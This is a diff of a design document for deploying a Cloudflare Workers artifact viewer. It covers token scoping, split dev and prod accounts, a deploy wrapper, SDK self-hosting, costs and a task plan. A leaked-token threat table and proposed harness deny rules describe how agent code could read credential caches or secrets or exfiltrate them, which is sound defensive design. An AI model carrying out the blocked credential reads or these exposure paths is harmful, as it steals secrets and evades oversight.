+- **Editor:** "Can read, update, deploy, and rename existing Workers, including script content, settings, schedules, versions, deployments, and observability. Cannot create or delete Workers."
+- "You cannot grant per-Worker access to a Worker that does not exist yet. Creating new Workers requires product-level `Admin` access."
+- Minimum roles for Wrangler: `wrangler deploy` of an existing Worker, `versions upload`/`deploy`, `rollback` and `secret put`/`delete` each need "`Editor` for that Worker".
+- Bindings: "You do not need separate permissions on the bound resources to deploy the Worker."
+- The legacy **Workers Scripts Edit** is replaced by "`Editor` at the Workers product scope", which is account-wide.
+- "Product-level Workers roles do not grant access to other Developer Platform products such as R2, D1, KV …"
+- "Custom Domains do not currently support per-Worker roles."
+- Wrangler must authenticate with an **account-owned** API token to use granular permissions; "`wrangler login` … does not currently support granular authorization" [V: https://developers.cloudflare.com/workers/authorization/].
 
-- The permissions reference lists **Workers Scripts Edit** ("Grants write access to Cloudflare Workers scripts") and **D1 Edit** ("Grants write access to D1") [V: https://developers.cloudflare.com/fundamentals/api/reference/permissions/].
-- The same page also renders a second table using **Write** in place of **Edit** (`Workers Scripts Write`, `D1 Write`), and the template page uses the Write names. I take these as the same groups under two labels [I]. The founder should pick whichever label the dashboard shows. **Edit is full CRUDL** ("`Edit` is full CRUDL … access") [V: create-token page].
+**Per-Worker Editor is preferred over legacy Workers Scripts Edit.** The option holds.
 
-**Why not the "Edit Cloudflare Workers" template:** Cloudflare's CI guide uses that template [V: https://developers.cloudflare.com/workers/ci-cd/external-cicd/github-actions/]. It bundles Workers Routes Write (zone), Workers Scripts Write, Workers KV Storage Write, Workers Tail Read, Workers R2 Storage Write, **Account Settings Read**, **User Details Read** and **User Memberships Read** [V: https://developers.cloudflare.com/fundamentals/api/reference/template/]. Every item beyond Scripts is dropped:
+**D1 has no per-database role for tokens in the public docs.** API tokens support "where available, resource-level permissions" [V: https://developers.cloudflare.com/workers/authorization/]. I found no D1 resource-level role. D1 access is therefore **product-level, meaning every D1 database in the account**:
 
-| Template item | Dropped because |
-| --- | --- |
-| Workers Routes (zone) | The founder attaches `speck.page` once in the dashboard (§2). Dev uses `workers.dev`. |
-| KV Storage | No KV in increment 1. |
-| R2 Storage | The founder creates the two buckets once. The Workers use bindings. Whether the deploy API validates a bucket binding without an R2 permission is **open question Q3**. If deploy fails without it, add **Workers R2 Storage Read** first, and **Edit** only by founder decision. |
-| Tail Read | Optional. Logs contain request URLs, and the link ids in them are capabilities. Add later if debugging needs it. |
-| Account Settings Read | "Grants read access to Account resources, account membership, and account level features" [V: permissions page]. Not needed when `CLOUDFLARE_ACCOUNT_ID` is supplied [I; confirmed or refuted by task 1's first deploy]. |
-| User Details / Memberships | User permissions; an account token cannot hold them anyway. |
+- The D1 query API accepts `D1 Metadata Read`, `D1 Read` or `D1 Write` [V: https://developers.cloudflare.com/api/resources/d1/subresources/database/methods/query/].
+- The legacy name **D1 Edit** shows as **D1 Write** in the second table of the permissions reference [V: https://developers.cloudflare.com/fundamentals/api/reference/permissions/], and "`Edit` is full CRUDL" [V: https://developers.cloudflare.com/fundamentals/api/get-started/create-token/].
+- If the token dialog offers D1 at product scope with the **Editor** role ("Cannot create or delete resources" [V: authorization overview]), prefer it to Write.
 
-**Why D1 Edit:** remote migrations (`wrangler d1 migrations apply --remote`) need it. The alternative is that the founder runs every schema change, which puts the founder in the loop for routine work, against AP-025.
+**Bootstrap (founder, once per account):**
 
-### 3.2 What a leaked token can and cannot do
+1. Create the two Workers by name. Per-Worker scope needs them to exist, so a dashboard "Hello World" with the exact name is enough.
+2. Create the D1 database and, after decision 4, the R2 bucket.
+3. Create the token.
+
+Agents never need Workers Admin.
+
+### 3.2 Two credentials, two accounts (B2)
+
+[V] Bindings need no permission on the bound resource. An Editor on *any* Worker can therefore deploy code bound to *any* D1 database, R2 bucket or KV namespace in the **same account**, and read or write it at runtime. In one account, a dev credential executed by unreviewed worktree code would always reach prod data. Per-Worker scoping cannot fix this; only an account boundary can.
+
+| | **Dev credential** | **Prod credential** |
+| --- | --- | --- |
+| Token | Account API token (`cfat_`) in the **dev** account, `spectral-dev-deploy` | Account API token in the **prod** account, `spectral-prod-deploy` |
+| Permissions | Workers **Editor** on `spectral-api-dev` and `spectral-view-dev`. D1 Editor if offered, else **D1 Write** (product scope). | Workers **Editor** on `spectral-api` and `spectral-view`. D1 Editor if offered, else **D1 Write** (product scope). |
+| Zone, user, billing, members, tokens | none | none |
+| Expiry | 90 days | 90 days |
+| IP filter | none | none (GitHub-hosted runners have no fixed IP [A]) |
+| Where it lives | `~/.config/spectral-plane/cloudflare-dev.json` (0600), already covered by the harness denies on `~/.config/spectral-plane/*` | **Only** in the GitHub environment `production`. Its deployment branch policy allows `main` only. It is never on the founder's machine and never in agent context. |
+| Who runs code with it | `scripts/agent-deploy` running **worktree** code, which is unreviewed | `.github/workflows/deploy-prod.yml` on push to `main`, running **merged** code that has passed `ci-local` and review |
+| Reaches | the dev account only | the prod account only |
+
+Both have a 90-day expiry. The founder rotates them by creating a new token, swapping the file or secret, and revoking the old one.
+
+**Why prod deploys run in CI rather than through a local wrapper:**
+
+- Any worktree process running as the same OS user can read any file that user can read.
+- A local prod token file would therefore be reachable by the dev path's npm packages, which is exactly the B2 exposure.
+- Keeping the prod secret in a branch-restricted GitHub environment means worktree code never runs where the prod secret exists. Pull-request workflows cannot reach it, because the environment allows `main` only [A: standard GitHub environment behaviour; the founder confirms when creating it].
+
+**The remaining path is through `main` itself.** An agent merges its own PRs (FDN-001), so a reviewed-but-malicious workflow change could exfiltrate the prod secret. Decision 3 adds founder-only review of `.github/workflows/**` (CODEOWNERS plus a ruleset). That control is repository administration, which is the founder's (FDN-005/007).
+
+**Residual risk of the dev credential, disclosed for approval.** Worktree code can read the dev token and use its full power inside the dev account: dev Workers, dev D1 and dev R2. The dev account holds only test data and `workers.dev` hosts on a different site from prod.
+
+### 3.3 What a leaked token can and cannot do (corrected)
+
+The two tokens are symmetric, each within its own account. For prod, "attached domain" means `speck.page`.
 
 | A leaked token **can** | A leaked token **cannot** |
 | --- | --- |
-| Upload, replace or delete **any** Worker script in the account, including prod `spectral-view`. It could therefore serve attacker HTML on `speck.page` and on `workers.dev` hosts, which is the most serious impact. | Read or change **billing**, payment methods or subscriptions (no Billing permission) |
-| Read the code and non-secret config of any Worker | Add or remove **account members**, or read the member list (no Account Settings or Memberships) |
-| Overwrite Worker secrets such as `PUBLISH_KEY_HASHES`, and so grant itself publishing. Reading secret values back is not possible through the API, as I understand it [I]. | Create, read or change **API tokens** (no API Tokens permission). It cannot mint a broader token. |
-| **Transitively, through a Worker it deploys:** read, write or delete any **R2 bucket, KV namespace, D1 database or Durable Object** in the account, because bindings need no token permission [I, from how bindings work]. This is why decision 1 matters. | Touch **DNS** of `speck.page` or any other zone, zone settings, SSL, WAF, Registrar, or transfer the domain (no zone permissions; Registrar is not even account-token compatible [V: account-owned-tokens page]) |
-| Run arbitrary SQL on, create or delete any D1 database in the account. It would get artifact metadata, `SHA-256` link hashes and principal labels, but not working links (§1.4). | Change **account settings**, Access/Zero Trust policies, or any non-Workers product |
-| Possibly change the account's `workers.dev` subdomain, which would break dev URLs. I believe this sits under Workers Scripts permissions [I, unverified]. | Incur charges on an account on the **Workers Free** plan: over-limit requests fail rather than bill [V: Workers limits, "Requests 100,000/day" on Free, https://developers.cloudflare.com/workers/platform/limits/]. **Caveat:** if R2 billing is enabled (Q1), a hostile Worker could generate R2 operations billed above the free tier. |
+| Update, deploy, roll back, **rename** and change settings of **its two named Workers** [V: Editor]. Prod: serve attacker HTML on `speck.page` through `spectral-view`, the most serious impact. Renaming would break the `workers.dev` hostnames. | Create or delete Workers, or touch **any other Worker** in the account [V: Editor, per-Worker scope] |
+| Through code it deploys, reach **at runtime** any D1 database, R2 bucket's objects, KV namespace or other bindable resource **in that account** [V: bindings need no permission]. It cannot administer buckets or namespaces that way [I]. | Reach **another account** (the account boundary) |
+| Read the **plaintext of existing secrets** (`PUBLISH_KEY_HASHES`) by deploying code that keeps the binding and prints it. The secrets API returns only name and type, but secrets are runtime bindings [I, per reviewer citation of https://developers.cloudflare.com/workers/configuration/secrets/]. It can also overwrite secrets. | Change the account's `workers.dev` **subdomain**. Subdomain Update accepts only "Workers Admin" or "Workers Scripts Write" [V: https://developers.cloudflare.com/api/resources/workers/subresources/subdomains/methods/update/]. This is a change from revision 1, where the legacy token *could*. |
+| Run any SQL on, and (with legacy D1 Write) create or delete, **any D1 database in that account** [V: query API accepts D1 Write; Edit is CRUDL]. That exposes artifact metadata and link *hashes*, not working links (§1.4). | Change **DNS** or zone settings, create ordinary zone **routes**, or touch the Registrar or SSL/WAF. These need separate zone permissions such as DNS Write and Workers Routes Write, which neither token has [V: permissions reference]. |
+| Cause **usage charges** in its account, if R2 has been subscribed (decision 4) or Workers Paid is enabled: a hostile Worker can generate billable R2 operations or requests [I]. On Workers Free, requests above 100,000/day fail rather than bill [V: https://developers.cloudflare.com/workers/platform/limits/]. | Read or change **billing**, the payment profile or subscriptions, which need Billing permissions [V: permissions reference] |
+| **Possibly** change or remove the Custom Domain on `speck.page`. **Discrepancy in the docs:** the authorization guide requires Editor *plus* zone Workers Routes Write and says Custom Domains do not support per-Worker roles [V], but the Domains Update API reference lists "Workers Editor / Workers Admin / Workers Scripts Write" as accepted, with no zone permission [V: https://developers.cloudflare.com/api/resources/workers/subresources/domains/methods/update/]. The public docs do not settle this, so the table does not promise "no Custom Domain impact". The CI-only placement (§3.2) is the mitigation. | List, add or remove **account members**, or create or list **API tokens** (separate Account Settings, Memberships and API Tokens permissions) [V: permissions reference] |
 
-**Detection:** new tokens use a scannable prefix (`cfat_`), "which allows credential scanning tools to detect leaked tokens" [V: account-owned-tokens page]. GitHub secret scanning on a public repository is expected to catch a committed token [I].
+**Detection:** account tokens use the scannable `cfat_` prefix [V: https://developers.cloudflare.com/fundamentals/api/get-started/account-owned-tokens/].
 
-### 3.3 Wrapper: `scripts/agent-deploy` (FDN-007 pattern)
+### 3.4 Dev wrapper `scripts/agent-deploy`, and the prod workflow
 
-Bash, Linux-first, per FDN-008. It has fixed verbs and no pass-through of arbitrary wrangler arguments:
+**The dev wrapper** is Bash per FDN-008. It has fixed verbs and **no prod mode**:
 
 ```text
-scripts/agent-deploy deploy  dev|prod api|view     # wrangler deploy --config <fixed path> --env <env>
-scripts/agent-deploy migrate dev|prod              # wrangler d1 migrations apply <db> --remote --env <env>
-scripts/agent-deploy secret  dev|prod api NAME     # value from stdin; NAME must be on a fixed allow-list
-scripts/agent-deploy verify                        # token status only (GET /accounts/<id>/tokens/verify)
+scripts/agent-deploy deploy  api|view        # wrangler deploy --config workers/<w>/wrangler.jsonc --env dev
+scripts/agent-deploy migrate                 # wrangler d1 migrations apply spectral --remote --env dev
+scripts/agent-deploy secret  NAME            # value from stdin; NAME on a fixed allow-list
+scripts/agent-deploy verify                  # GET /accounts/<id>/tokens/verify
 ```
 
-Behaviour [R]:
+Behaviour:
 
-1. **Fails closed** if the token file is missing or unreadable. There is no fallback to `wrangler login` or OAuth.
-2. **Prod builds from reviewed code only.** For `prod` it runs `git archive origin/main` into a fresh `$TMPDIR/spectral-plane/deploy.XXXX`, then `npm ci --ignore-scripts` there. The code that runs while the token is in the environment therefore comes from merged, reviewed code and lockfile-verified packages, not from the agent's working tree or `node_modules`. For `dev` it uses the worktree, but the same checks apply.
-3. **Refuses risky configs.** It refuses a wrangler config that has a `build` section, because a custom build `command` is "executed in the `sh` shell" during deploy [V: https://developers.cloudflare.com/workers/wrangler/custom-builds/] and would inherit the token. It also refuses `routes`/`custom_domain` (the founder owns the prod domain) and any `.env`/`.dev.vars` in the deploy directory, because Wrangler reads system variables from `.env` files [V: https://developers.cloudflare.com/workers/wrangler/system-environment-variables/].
-4. **Runs with a clean environment:** `env -i HOME="$scratch" PATH=/usr/bin:/bin:<node dir> CLOUDFLARE_ACCOUNT_ID=… CLOUDFLARE_API_TOKEN=… WRANGLER_SEND_METRICS=false`. That drops `NODE_OPTIONS`, `WRANGLER_LOG`, proxies, and any token-printing debug level. `set +x` throughout. Output passes through a filter that redacts `cfat_[A-Za-z0-9_-]+`.
-5. **Tests offline:** `scripts/agent-deploy.test.sh` stubs `wrangler` and `npm` and runs in `ci-local`. It asserts the env scrubbing, the refusals, prod-from-`origin/main`, and the absence of the token in output.
+- **Fails closed** without the dev token file. There is no fallback to OAuth.
+- **Refuses risky configs:**
+  - a config with a `build` section, because the command "is executed in the `sh` shell" [V: https://developers.cloudflare.com/workers/wrangler/custom-builds/];
+  - `routes` or `custom_domain`;
+  - an `account_id` that differs from the dev account;
+  - any `.env` or `.dev.vars` file, because Wrangler reads system variables from `.env` [V: https://developers.cloudflare.com/workers/wrangler/system-environment-variables/].
+- **Runs with a clean environment:** `env -i` with only `HOME`, a fixed `PATH`, `CLOUDFLARE_ACCOUNT_ID`, `CLOUDFLARE_API_TOKEN` and `WRANGLER_SEND_METRICS=false`.
+- **Redacts output** matching `cfat_…`.
+- **Tested offline** by `scripts/agent-deploy.test.sh` with a stubbed `wrangler`, in `ci-local`.
 
-**Honest limit [I]:** like FDN-007, this protects against *accidental* exposure and enforces policy for a cooperating agent. It is not a boundary against a deliberately hostile process running as the same OS user, which could read the file by a path the text-matching rules don't catch. The token's scope must therefore be acceptable if leaked (§3.2). Point 2 is the strongest control: in prod, only reviewed code runs with the token.
+These measures prevent accidental exposure only. As §3.2 discloses, the dev token is exposed to worktree code by design.
 
-### 3.4 Proposed harness rules (do not edit `opencode.jsonc`; founder or executive applies)
+**The prod workflow `deploy-prod.yml`** runs on push to `main`, in environment `production`:
+
+1. `npm ci --ignore-scripts`.
+2. The same config refusals as the wrapper.
+3. `wrangler d1 migrations apply --remote`.
+4. `wrangler deploy` for `api`, then `view`.
+
+Cloudflare's own CI guide uses repository secrets with `cloudflare/wrangler-action` [V: https://developers.cloudflare.com/workers/ci-cd/external-cicd/github-actions/]. We use an **environment** secret instead, so that only `main` can reach it.
+
+Founder actions:
+
+- Create the environment, its branch policy and the secret.
+- Add the workflows review rule (decision 3).
+- Approve the workflow file, which changes CI.
+
+**Harness rules (proposal; `opencode.jsonc` not edited):**
 
 ```jsonc
 { "action": "shell", "resource": "*scripts/agent-deploy *", "effect": "allow" },
-// raw wrangler stays denied (existing "wrangler *", "npx wrangler *"); close common aliases:
 { "action": "shell", "resource": "*node_modules/.bin/wrangler*", "effect": "deny" },
 { "action": "shell", "resource": "npm exec wrangler*", "effect": "deny" },
 { "action": "shell", "resource": "npm exec -- wrangler*", "effect": "deny" },
-// Wrangler's OAuth cache from any past founder `wrangler login` (path per OS; macOS shown) [I]:
-{ "action": "read", "resource": "~/Library/Preferences/.wrangler/*", "effect": "deny" },
+{ "action": "read", "resource": "~/Library/Preferences/.wrangler/*", "effect": "deny" },  // Wrangler OAuth cache [I]
 { "action": "read", "resource": "~/.wrangler/*", "effect": "deny" },
 { "action": "shell", "resource": "*.wrangler/config*", "effect": "deny" },
 { "action": "read", "resource": "*.dev.vars*", "effect": "deny" }
 ```
 
-- **Founder action:** if `wrangler login` was ever run on this machine, run `wrangler logout` there. An OAuth session would grant far more than this token and would bypass the wrapper.
-- **Local dev without deny rules getting in the way:** `npm run dev` runs `wrangler dev` with local bindings only. It is not matched by the denies and needs no credential. With no token in the environment and no OAuth cache, any remote operation fails closed [I].
+- **Founder:** run `wrangler logout` on this machine if you have ever logged in. OAuth is not granular [V, above] and would bypass the wrapper.
+- `npm run dev` (local `wrangler dev`, local bindings) needs no credential.
 
 ## 4. DIS-006: UI SDK loading
 
-The SDK is `@ui-sdk/web`, AP-013's standard. Its artifact guide loads `<script type="module" src="https://cdn.jsdelivr.net/npm/@ui-sdk/web@<version>/browser/web.js">` pinned to an exact version, and inlines or self-publishes `web.css` [V: https://ui-sdk.dev/docs/guides/claude-artifacts]. The package is Apache-2.0, latest `0.1.0-beta.23`, with 20 published versions [V: https://registry.npmjs.org/@ui-sdk%2Fweb].
+The SDK is `@ui-sdk/web` (AP-013). Its artifact guide loads `<script type="module" src="https://cdn.jsdelivr.net/npm/@ui-sdk/web@<version>/browser/web.js">` pinned to an exact version [V: https://ui-sdk.dev/docs/guides/claude-artifacts]. It is Apache-2.0, with latest `0.1.0-beta.23` [V: https://registry.npmjs.org/@ui-sdk%2Fweb].
 
-| | Pinned CDN (jsDelivr) | **Self-host on the artifact origin [R]** |
+| | Pinned CDN | **Self-host on the artifact origin [R]** |
 | --- | --- | --- |
-| Durability (tenet 2, "outlive the chat") | Depends on a third party keeping the version online | We keep every version we ever served |
-| Guest privacy | jsDelivr sees every guest's IP and timing | No third party |
-| CSP | Adds `https://cdn.jsdelivr.net/npm/@ui-sdk/web@<v>/` to `script-src`. CSP path matching is relaxed after redirects [I], and the host serves all of npm. | Only `https://<artifact-origin>/_sdk/` |
+| Durability | Third party | Every version we have served stays available |
+| Guest privacy | jsDelivr sees guests | No third party |
+| CSP | Adds a jsDelivr path. Paths are relaxed after redirects, and the host serves all of npm. | Only `https://<artifact-origin>/_sdk/` |
 | Cost | $0 | $0: "Requests to static assets are free and unlimited" [V: https://developers.cloudflare.com/workers/platform/pricing/] |
-| Work | None | Vendor pinned versions into the viewer's static assets. A script rewrites the CDN URL to `/_sdk/@ui-sdk/web@<v>/browser/web.js` on publish, or authors use the local path. |
-| Licence | n/a | Apache-2.0 allows redistribution with its NOTICE/LICENSE, which we ship alongside |
 
-**Recommendation:**
+**Self-hosting rules:**
 
-- Serve `/_sdk/@ui-sdk/web@<exact version>/…` from the viewer Worker's static assets, immutable per version.
-- Add new versions by PR (allow-list). Never use `latest`.
-- Add a `_headers` file for `/_sdk/*`. `_headers` rules are applied to static-asset responses [V: https://developers.cloudflare.com/workers/static-assets/headers/]. It sets:
+- **Paths and versions.** Assets live at `/_sdk/@ui-sdk/web@<exact version>/…`. Versions are added by PR from an allow-list, never `latest`. LICENSE and NOTICE ship alongside.
+- **File types.** Only `.js`, `.mjs`, `.css`, `.woff2` and `.map` files are vendored. No `.html` or `.svg` file can ever be served there as a same-origin document.
+- **No redirects.** Set `"html_handling": "none"`. The default `auto-trailing-slash` issues `307` redirects, and `none` disables that [V: https://developers.cloudflare.com/workers/static-assets/routing/advanced/html-handling/ and https://developers.cloudflare.com/workers/wrangler/configuration/]. No redirect may ever exist in `/_sdk/` (§1.5 N3).
+- **The asset directory holds only `_sdk/`,** so `/a/*` and every other path go to the Worker. The Worker serves no file system.
+- **`_headers` for `/_sdk/*`:**
 
   ```text
   /_sdk/*
     Access-Control-Allow-Origin: *
     Cross-Origin-Resource-Policy: cross-origin
+    Content-Security-Policy: sandbox; default-src 'none'
     Cache-Control: public, max-age=31536000, immutable
     X-Content-Type-Options: nosniff
   ```
 
-  **Why ACAO is required [I]:** `type="module"` scripts are fetched in CORS mode. A sandboxed artifact has an opaque origin (`Origin: null`), so even a same-host module load is cross-origin. Without `Access-Control-Allow-Origin: *` the SDK would fail to load. Task 3 checks this in a real browser.
-- **Resulting CSP:** the one in §1.5. `script-src 'unsafe-inline' https://<artifact-origin>/_sdk/`. I use the explicit origin rather than `'self'` because how `'self'` matches inside a CSP-sandboxed (opaque-origin) document is a subtlety I did not verify [I]. Publishing could optionally rewrite jsDelivr `@ui-sdk/web@<v>` URLs to the self-hosted path. If a requested version isn't vendored, reject the publish with a clear error rather than allowing the CDN.
+  - The `sandbox` CSP covers direct navigation to an SDK file. It has no effect when the file is loaded as a subresource [I].
+  - ACAO is needed because module scripts are fetched in CORS mode and a sandboxed document sends `Origin: null` [I; tested in Task C]. ACAO appears **only** on `/_sdk/*`, never on `/a/*`.
 
-## 5. Toolchain proposal (for founder or executive approval; not decisions)
+**Resulting artifact CSP:** see §1.5. It uses the explicit origin rather than `'self'`, because how `'self'` behaves in a sandboxed document was not verified [I].
 
-| Item | Proposal | Why |
-| --- | --- | --- |
-| Runtime | Node.js 26 (local `v26.14.0`), pinned via `.nvmrc` and `engines` | Same as the T-0004 benchmark (`experiments/T-0004/languages.conf`) |
-| Package manager | **npm** (11.x, ships with Node) with a committed `package-lock.json`, `npm ci --ignore-scripts` in CI and deploy | One fewer tool. The benchmark used npm. pnpm 12.25.1 is a fine alternative if workspaces grow. Still open per AGENTS.md. |
-| Layout | One npm workspace: `packages/core`, `workers/api`, `workers/view` | Modular monolith (AP-008). The core imports no Workers types. |
-| Workers CLI | `wrangler` pinned exactly at **4.170.0** (npm latest, 2026-12-02), devDependency | Pinned so deploy behaviour changes only by PR |
-| Tests | Vitest 5.x with **`@cloudflare/vitest-plugin` 1.10.2**, which "runs your Vitest tests inside the Workers runtime" with local bindings via Miniflare. It "replaces `@cloudflare/vitest-pool-workers`" [V: https://developers.cloudflare.com/workers/testing/vitest-integration/ and …/migrate-to-vitest-plugin/] | Real `workerd`, local D1/R2, offline. Core tests run in plain Vitest. |
-| Browser check | Playwright (Chromium) E2E against `wrangler dev` locally: asserts the CSP sandbox, blocked `fetch`, unreadable `document.cookie`, and that the SDK loads | Proves §1.5 and §4 behaviourally (AP-017) rather than by header snapshot |
-| TypeScript | `tsc --noEmit` type check (npm latest `typescript` is 7.0.2) | |
-| Local loop | `npm run dev` → `wrangler dev` for both Workers with local bindings, no credentials | |
-| CI | `scripts/ci-local` gains one step: if `package.json` exists, `npm ci --ignore-scripts && npm run check && npm test` (Playwright as a separate opt-in step until browsers are cached on the runner). The GitHub workflow needs `actions/setup-node`. That is a change to `.github/workflows/work-check.yml` (not a governance file under AGENTS.md, but it touches the required check, so the executive should approve it). | One definition of checks (FDN-005) |
+## 5. Toolchain proposal (not decisions)
+
+| Item | Proposal |
+| --- | --- |
+| Runtime | Node.js 26, pinned in `.nvmrc` and `engines`. This matches the T-0004 benchmark. |
+| Package manager | npm 11 with a committed lockfile. Install with `npm ci --ignore-scripts`. Still open per AGENTS.md. |
+| Layout | One workspace: `packages/core`, `workers/api`, `workers/view` (AP-008) |
+| Workers CLI | `wrangler` pinned exactly at 4.170.0 [V: npm latest, 2026-12-02] |
+| Tests | Vitest 5 with `@cloudflare/vitest-plugin` 1.10.2, which runs tests "inside the Workers runtime" and "replaces `@cloudflare/vitest-pool-workers`" [V: https://developers.cloudflare.com/workers/testing/vitest-integration/]. Playwright (Chromium) for §7's browser tests. |
+| CI | `scripts/ci-local` gains a Node step (`npm ci --ignore-scripts && npm run check && npm test`), and the workflow gains `setup-node`. Prod deploy is a separate workflow (§3.4). Both need executive or founder approval because they touch CI. |
 
 ## 6. Cost (increment 1, dogfood scale)
 
 **Assumptions [A]:**
 
-- 300 publishes per month.
-- 30,000 artifact views per month (1,000 per day).
-- Mean HTML size 200 KB; every version kept.
-- 1 SDK asset fetch per view.
-- 10 API metadata reads per day.
+- 300 publishes/month.
+- 30,000 views/month (1,000/day).
+- 200 KB mean HTML; all versions kept.
+- 10 API reads/day.
+- The prod account carries the load. The dev account carries test traffic far below the free tiers.
 
 | Meter | Usage (arithmetic) | Free allowance [V] | Cost |
 | --- | --- | --- | --- |
-| Worker requests | views 1,000/day + API (300/30 ≈ 10 publishes + 10 reads)/day ≈ **1,020/day** | 100,000/day (Workers Free) [pricing page] | $0 |
-| Static-asset requests (SDK) | 1,000/day | free and unlimited [pricing page] | $0 |
-| R2 storage | 300 × 0.2 MB = **0.06 GB** added per month | 10 GB-month [R2 pricing] | $0 |
-| R2 Class A (put) | **300/month** | 1,000,000/month | $0 |
-| R2 Class B (get) | **30,000/month** | 10,000,000/month | $0 |
-| D1 rows read | ~3 rows/view × 1,000 + small ≈ **3,100/day** | 5,000,000/day [D1 pricing] | $0 |
-| D1 rows written | ~3 rows/publish × 10 ≈ **30/day** | 100,000/day | $0 |
-| D1 storage | well under 1 MB/month | 5 GB total (500 MB per database) | $0 |
-| Domain (FDN-003, already approved) | $10.20/year ÷ 12 | n/a | **$0.85** |
+| Worker requests | 1,000 views + 300/30 publishes + 10 reads = **1,020/day** | 100,000/day | $0 |
+| Static assets (SDK) | about 1,000/day | free and unlimited | $0 |
+| R2 storage | 300 × 0.2 MB = **0.06 GB** added per month | 10 GB-month | $0 |
+| R2 Class A / B | **300** / **30,000** per month | 1M / 10M per month | $0 |
+| D1 rows read / written | about 3 × 1,000 = **~3,000/day** / 3 × 10 = **30/day**, before index overhead | 5M / 100k per day | $0 |
+| Domain (FDN-003) | $10.20/year ÷ 12 | n/a | **$0.85** |
 | **Total** | | | **≈ $0.85/month** of $15 |
 
 **Headroom:**
 
-- Workers Free reaches its daily limit at roughly 98× this view rate: (100,000 − 20) ÷ 1,020 ≈ 98.
-- The first binding limit is Workers' 100,000 requests/day. When it is reached, Workers fail closed until 00:00 UTC (R-0001 §4.5) rather than billing.
+- Views alone could grow to (100,000 − 20) ÷ 1,000 ≈ **100×** before the Workers Free daily limit. All requests together reach it at (100,000 ÷ 1,020) ≈ 98×.
+- Retained R2 storage passes 10 GB after about 10 ÷ 0.06 ≈ 167 months.
+- On Free, exhausting the limit returns errors rather than charges (R-0001 §4.5).
 
 **What could incur charges:**
 
-1. **Upgrading to Workers Paid:** $5.00/month minimum [V: pricing page, example 1 "Subscription $5.00"]. Not needed for increment 1. It becomes a founder decision when real viewers arrive.
-2. **R2 above its free tier, if a payment method is on file:** $0.015/GB-month, $4.50 per million Class A, $0.36 per million Class B [V: R2 pricing]. At the volumes above this is $0. Whether enabling R2 at all requires a payment method or subscription step is **Q1**: Cloudflare's billing policy describes "Enable" as purchasing a subscription for paid add-ons [V: https://developers.cloudflare.com/billing/understand/billing-policy/], and I could not confirm from public docs whether R2's free tier goes through that flow.
-3. **More than 10 D1 databases:** impossible on Free.
+1. Workers Paid: a $5.00/month minimum [V: pricing page]. Not needed for increment 1.
+2. **R2:** the subscription checkout (decision 4) means usage above the free tier is billed at $0.015/GB-month, $4.50 per million Class A and $0.36 per million Class B [V: R2 pricing]. The free allowance is not a cap.
+3. **GitHub Actions** for prod deploys: free for public repositories [A: GitHub's published policy, not verified in this task].
 
 ## 7. Implementation plan (smallest first)
 
-**Task A: core, API Worker and dev deploy path (workers.dev only).**
-- Scope:
-  - `packages/core` with `publishArtifact` and `getArtifact`.
-  - `workers/api` with the HTTP and MCP adapters, D1 migrations, R2 binding, and `PUBLISH_KEY_HASHES`.
-  - `scripts/agent-deploy` with its offline test.
-  - The `ci-local` Node step.
-- Acceptance criteria:
-  1. Vitest-plugin tests: publish over HTTP and over MCP calls the same core function; the stored blob and D1 rows match.
-  2. Validation limits match T-0004 (byte and code-point edge cases).
-  3. A missing or wrong key gets 401 / `isError`.
-  4. No `Access-Control-Allow-Origin` header and no `Set-Cookie` on any API response.
-  5. `agent-deploy.test.sh` passes in `ci-local`.
-  6. After the founder creates the token, buckets and DB, one `scripts/agent-deploy deploy dev api` succeeds. Its permission outcome answers Q3 and Account Settings, and is recorded.
-  7. `curl` and one MCP client with a descriptive UA reach `/healthz` (no 1010).
-- Needs from the founder: decisions 1, 2 and 4; the token, `workers.dev` subdomain, D1 `spectral-dev` and R2 bucket created by the founder.
+**Task A: core, API Worker and dev deploy (dev account, workers.dev only).**
 
-**Task B: viewer Worker and link scheme (workers.dev only).**
-- Scope:
-  - `workers/view` with `/a/<linkId>` via RPC `resolve`.
-  - `links` table, link minting in `publishArtifact`, and the §1.5 headers.
-  - `robots.txt`; `preview_urls: false` on both Workers.
-- Acceptance criteria:
-  1. Unknown and revoked ids return identical 404s.
-  2. Only hashes are stored.
-  3. A Playwright test on the deployed dev viewer confirms that, inside an artifact, `document.cookie` access and `localStorage` fail; `fetch` to the API origin is blocked by CSP; and the response headers match §1.5 exactly.
-  4. `spectral-view` has no D1 or R2 binding (asserted from the wrangler config in a test).
+Scope:
 
-**Task C: self-hosted SDK (DIS-006).**
-- Scope: vendor an allow-listed `@ui-sdk/web` version into the viewer's static assets with `_headers` (§4); a publish-time check that rejects non-vendored SDK versions.
-- Acceptance criteria:
-  1. A Playwright test renders a sample artifact using an SDK component from `/_sdk/` under the sandbox CSP, and the console shows no CSP violations.
-  2. Removing ACAO in a test makes it fail, which proves the header is required.
-  3. LICENSE/NOTICE are shipped.
+- `packages/core`, including link minting.
+- `workers/api` with the HTTP and MCP adapters, D1 migrations, R2 binding and `PUBLISH_KEY_HASHES`.
+- `scripts/agent-deploy` and its offline test.
+- The `ci-local` Node step.
 
-**Task D: prod on speck.page (after founder decisions 3 and 5).**
-- Scope: the founder attaches the `speck.page` Custom Domain to `spectral-view` and adds the anti-spoofing DNS records; prod D1/R2; `agent-deploy deploy prod` from `origin/main`.
-- Acceptance criteria:
-  1. The Task B Playwright test passes against `https://speck.page`.
-  2. A second prod deploy leaves the dashboard Custom Domain in place (answers Q2).
-  3. The dogfood artifact (the executive plan viewer) is published by an agent and opened by the founder as a guest.
+Acceptance criteria:
+
+1. One core function serves both adapters (Vitest plugin).
+2. The T-0004 validation edge cases pass.
+3. 401 or `isError` without a valid key.
+4. No ACAO and no `Set-Cookie` on any API response.
+5. `viewUrl` is returned only by publish; `getArtifact` never returns it; only `link_hash` is stored.
+6. A test asserts that no log line contains `/a/` followed by a link id.
+7. `agent-deploy.test.sh` passes, including the refusals and the absence of any prod mode.
+8. After founder bootstrap: one `agent-deploy deploy api` succeeds with the per-Worker Editor token. Record whether D1 Write was required.
+9. `curl` and one MCP client with a descriptive User-Agent reach `/healthz` without a 1010 error.
+
+Needs from the founder: decisions 1, 2, 4 and 6, and the dev-account bootstrap (§3.1). This task does not need the prod account or a domain.
+
+**Task B: viewer and isolation tests (dev account).**
+
+Scope:
+
+- `workers/view` with `/a/<linkId>` via RPC.
+- The `withSecurityHeaders()` invariant.
+- `robots.txt`.
+- `preview_urls: false`.
+
+Acceptance criteria, each as a test:
+
+1. **Fail-closed headers.** Each of these returns the exact §1.5 header set, with fixed non-artifact bodies on non-200 responses:
